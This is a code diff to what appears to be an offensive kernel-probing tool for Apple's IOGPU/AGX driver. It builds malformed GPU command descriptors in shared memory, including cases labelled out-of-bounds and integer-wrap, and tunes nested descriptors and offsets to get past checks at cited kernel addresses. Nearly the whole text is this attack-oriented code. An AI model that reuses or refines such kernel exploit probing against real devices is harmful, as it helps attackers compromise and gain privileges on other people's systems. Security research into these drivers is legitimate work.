@@ -1761,16 +1761,17 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                             }
                         }
                         if (subHitSz > 0) {
-                            const char *c2Names[21] = {
+                            const char *c2Names[24] = {
                                 "c2_cnt1", "c2_max1", "c2_oob10e", "c2_hi15",
                                 "c3_cnt1", "c3_oob10e", "c3_wrap2c", "c3_wrap30",
                                 "c3_res_oob", "c3_res_wrap",
                                 "c3_f252_1", "c3_f252_oob", "c6_nonzero", "c1_probe",
-                                "c6_evport", "c6_evport_oob", "c1_grid", "c1_grid_ext",
-                                "c7_nested_c2", "c7_nested_c3", "c6_evport_0"
+                                "c6_sig_only", "c6_wait_zero", "c1_grid", "c1_grid_ext",
+                                "c7_nested_c1", "c7_nested_c1_grid", "c6_evport_0",
+                                "c6_wait_one", "c6_evport_oob", "c1_grid_res"
                             };
                             uint8_t *cqTmpIn = (uint8_t *)calloc(1, cqHitSz ? cqHitSz : 0x408);
-                            for (int ci = 0; ci < 21; ci++) {
+                            for (int ci = 0; ci < 24; ci++) {
                                 uint32_t qIdTmp = cqId;
                                 BOOL createdTmp = NO;
                                 if (cqTmpIn && cqHitSz >= 0x408) {
@@ -1789,11 +1790,11 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                         }
                                     }
                                 }
-                                memset((void *)(uintptr_t)cmdShm[0], 0, 0x1000);
+                                memset((void *)(uintptr_t)cmdShm[0], 0, 0x2000);
                                 memset((void *)(uintptr_t)segShm[0], 0, 0x200);
                                 uint32_t prevTail = 0;
                                 if (nqKr == KERN_SUCCESS && nqOut[0]) {
-                                    prevTail = ((const uint32_t *)(uintptr_t)nqOut[0])[2];
+                                    prevTail = ((const volatile uint32_t *)(uintptr_t)nqOut[0])[2];
                                 }
                                 uint32_t ctype = 2U;
                                 uint32_t dataBytes = 0x488U;
@@ -1801,19 +1802,16 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                 if (ci >= 4 && ci <= 11) {
                                     ctype = 3U;
                                     dataBytes = 0x268U;
-                                } else if (ci == 12 || ci == 14 || ci == 15 || ci == 20) {
+                                } else if (ci == 12 || ci == 14 || ci == 15 || ci == 20 || ci == 21 || ci == 22) {
                                     ctype = 6U;
                                     dataBytes = 0x40U;
-                                } else if (ci == 13 || ci == 16 || ci == 17) {
+                                } else if (ci == 13 || ci == 16 || ci == 17 || ci == 23) {
                                     ctype = 1U;
                                     dataBytes = 0x9a8U;
-                                } else if (ci == 18) {
+                                } else if (ci == 18 || ci == 19) {
                                     ctype = 7U;
-                                    // 0xfffffff0083d2c88 calls AGXParser on sliceStream ([x19+0xd0]); inner descriptor must be inside sliceBytes
-                                    dataBytes = 0x9a8U + 0xc0U + 0x488U;
-                                } else if (ci == 19) {
-                                    ctype = 7U;
-                                    dataBytes = 0x9a8U + 0xc0U + 0x268U;
+                                    // 0xfffffff0083d2ca0 enforces inner ctype == 1 (0x9a8B) inside sliceStream ([x19+0xd0])
+                                    dataBytes = 0x9a8U + 0xc0U + 0x9a8U;
                                 }
                                 uint32_t sliceBytes = dataBytes;
                                 uint32_t totalBytes = 8U + 0xc0U + sliceBytes + tailBytes;
@@ -1863,11 +1861,11 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                         memcpy(cmdData + 0x108, &v30, 4);
                                     }
                                 } else if (ctype == 6U) {
-                                    // 0xfffffff0083440d4 validates BOTH +0x18 (w1) and +0x1c (w20) as IOSurfaceSharedEvent (sel=36) ports
-                                    uint64_t val0 = (ci == 15) ? 0xffffffffffffffffULL : 1ULL;
-                                    uint64_t val1 = (ci == 12) ? 1ULL : (evId36 ? evId36 : 1ULL);
+                                    // 0xfffffff0083440d4 dispatches wait (+0x00/+0x18) then signal (+0x08/+0x1c) on IOSurfaceSharedEvent (sel=36)
+                                    uint64_t val0 = (ci == 15) ? 0ULL : ((ci == 22) ? 0xffffffffffffffffULL : 1ULL);
+                                    uint64_t val1 = (ci == 12) ? 1ULL : ((ci == 14) ? 1ULL : ((ci == 15) ? 2ULL : ((ci == 21) ? 3ULL : (evId36 ? evId36 : 1ULL))));
                                     uint64_t val2 = 1ULL;
-                                    uint32_t p36 = (ci == 12) ? 0U : evPort36;
+                                    uint32_t p36 = (ci == 12 || ci == 14) ? 0U : evPort36;
                                     uint32_t p36b = (ci == 12) ? 1U : ((ci == 20) ? 0U : evPort36);
                                     memcpy(cmdData + 0x00, &val0, 8);
                                     memcpy(cmdData + 0x08, &val1, 8);
@@ -1877,7 +1875,7 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                 } else if (ctype == 1U) {
                                     uint32_t one = 1U;
                                     memcpy(cmdData + 0x00, &one, 4);
-                                    if (ci == 16 || ci == 17) {
+                                    if (ci == 16 || ci == 17 || ci == 23) {
                                         uint32_t noRes = 0xffffffffU;
                                         memcpy(cmdData + 0x24c, &noRes, 4);
                                         memcpy(cmdData + 0x254, &noRes, 4);
@@ -1887,7 +1885,7 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                         memcpy(cmdData + 0x234, &tgSz, 4);
                                         uint32_t dims[6] = { 1U, 1U, 1U, 1U, 1U, 1U };
                                         memcpy(cmdData + 0x818, dims, sizeof(dims));
-                                        if (ci == 17) {
+                                        if (ci == 17 || ci == 23) {
                                             cmdData[0x1b8] |= 0x01U;
                                             uint32_t sz1bc = 16U;
                                             memcpy(cmdData + 0x1bc, &sz1bc, 4);
@@ -1899,27 +1897,48 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                         }
                                     }
                                 } else if (ctype == 7U) {
-                                    // 0xfffffff0083d2bb0 reads 0x9a8B from sliceStream, then 0xfffffff0083d2c88 parses nested 0xc0 descriptor from same sliceStream
+                                    // 0xfffffff0083d2bb0 reads 0x9a8B, then 0xfffffff0083d2c88 parses nested 0xc0 descriptor (must have innerType == 1)
                                     uint32_t one = 1U;
                                     uint32_t noRes = 0xffffffffU;
                                     memcpy(cmdData + 0x00, &one, 4);
+                                    memcpy(cmdData + 0x24c, &noRes, 4);
                                     memcpy(cmdData + 0x254, &noRes, 4);
+                                    memcpy(cmdData + 0x638, &noRes, 4);
+                                    memcpy(cmdData + 0x640, &noRes, 4);
+                                    uint32_t tgSz = 64U;
+                                    uint32_t dims[6] = { 1U, 1U, 1U, 1U, 1U, 1U };
+                                    if (ci == 19) {
+                                        memcpy(cmdData + 0x234, &tgSz, 4);
+                                        memcpy(cmdData + 0x818, dims, sizeof(dims));
+                                        cmdData[0x1b8] |= 0x01U;
+                                        uint32_t sz1bc = 16U;
+                                        memcpy(cmdData + 0x1bc, &sz1bc, 4);
+                                        uint32_t grid3[6] = { 1U, 1U, 1U, 8U, 8U, 1U };
+                                        memcpy(cmdData + 0x1e0, grid3, sizeof(grid3));
+                                        memcpy(cmdData + 0x200, &one, 4);
+                                        memcpy(cmdData + 0x230, &tgSz, 4);
+                                    }
                                     uint8_t *innerDesc = cmdData + 0x9a8U;
-                                    uint32_t innerType = (ci == 18) ? 2U : 3U;
-                                    uint32_t innerSlice = (ci == 18) ? 0x488U : 0x268U;
+                                    uint32_t innerType = 1U;
+                                    uint32_t innerSlice = 0x9a8U;
                                     memcpy(innerDesc + 0x9c, &innerSlice, 4);
                                     memcpy(innerDesc + 0xa0, &innerType, 4);
                                     uint8_t *innerData = innerDesc + 0xc0;
-                                    if (innerType == 2U) {
-                                        memcpy(innerData + 0x388, &noRes, 4);
-                                        uint32_t *icnt = (uint32_t *)(innerData + 0x23c);
-                                        icnt[1] = 1U;
-                                    } else {
-                                        memcpy(innerData + 0x254, &noRes, 4);
-                                        innerData[0x14d] |= 0x01U;
-                                        innerData[0x1f5] |= 0x01U;
-                                        uint32_t *icnt = (uint32_t *)(innerData + 0x10c);
-                                        icnt[1] = 1U;
+                                    memcpy(innerData + 0x00, &one, 4);
+                                    memcpy(innerData + 0x24c, &noRes, 4);
+                                    memcpy(innerData + 0x254, &noRes, 4);
+                                    memcpy(innerData + 0x638, &noRes, 4);
+                                    memcpy(innerData + 0x640, &noRes, 4);
+                                    if (ci == 19) {
+                                        memcpy(innerData + 0x234, &tgSz, 4);
+                                        memcpy(innerData + 0x818, dims, sizeof(dims));
+                                        innerData[0x1b8] |= 0x01U;
+                                        uint32_t sz1bc = 16U;
+                                        memcpy(innerData + 0x1bc, &sz1bc, 4);
+                                        uint32_t grid3[6] = { 1U, 1U, 1U, 8U, 8U, 1U };
+                                        memcpy(innerData + 0x1e0, grid3, sizeof(grid3));
+                                        memcpy(innerData + 0x200, &one, 4);
+                                        memcpy(innerData + 0x230, &tgSz, 4);
                                     }
                                 }
                                 kEnd = totalBytes;
@@ -1929,7 +1948,7 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                 kSeg[7] = kEnd;
                                 kSeg[8] = 0;
                                 kSeg[11] = 0;
-                                if ((ci == 8 || ci == 9 || ci == 11) && resKr == KERN_SUCCESS && resId != 0) {
+                                if ((ci == 8 || ci == 9 || ci == 11 || ci == 23) && resKr == KERN_SUCCESS && resId != 0) {
                                     kSeg[11] = 1;
                                     uint8_t *rg = (uint8_t *)(kSeg + 12);
                                     uint32_t rId32 = resId;
@@ -1949,17 +1968,17 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                 uint32_t nqSt0 = 0xffffffffU, nqSt1 = 0xffffffffU, nqSz0 = 0;
                                 uint64_t nqPos = 0;
                                 if (nqKr == KERN_SUCCESS && nqOut[0]) {
-                                    const uint8_t *nqb = (const uint8_t *)(uintptr_t)nqOut[0];
-                                    const uint32_t *nq32 = (const uint32_t *)nqb;
-                                    nqPos = ((const uint64_t *)nqb)[1];
+                                    const volatile uint8_t *nqb = (const volatile uint8_t *)(uintptr_t)nqOut[0];
+                                    const volatile uint32_t *nq32 = (const volatile uint32_t *)nqb;
+                                    nqPos = ((const volatile uint64_t *)nqb)[1];
                                     newTail = nq32[2];
                                     // IODataQueueMemory header is 0x0cB (queueSize, head, tail); each IODataQueueEntry is 4B size + 0x28B data
                                     if (newTail > prevTail && (0x0cU + prevTail + 0x2cU) <= 0x1000U) {
                                         size_t off0 = 0x0cU + prevTail;
-                                        memcpy(&nqSz0, nqb + off0, 4);
-                                        memcpy(&nqSt0, nqb + off0 + 4 + 0x18, 4);
+                                        nqSz0 = *(const volatile uint32_t *)(nqb + off0);
+                                        nqSt0 = *(const volatile uint32_t *)(nqb + off0 + 4 + 0x18);
                                         if ((newTail - prevTail) >= 0x58U && (off0 + 0x58U) <= 0x1000U) {
-                                            memcpy(&nqSt1, nqb + off0 + 0x2cU + 4 + 0x18, 4);
+                                            nqSt1 = *(const volatile uint32_t *)(nqb + off0 + 0x2cU + 4 + 0x18);
                                         }
                                     }
                                 }
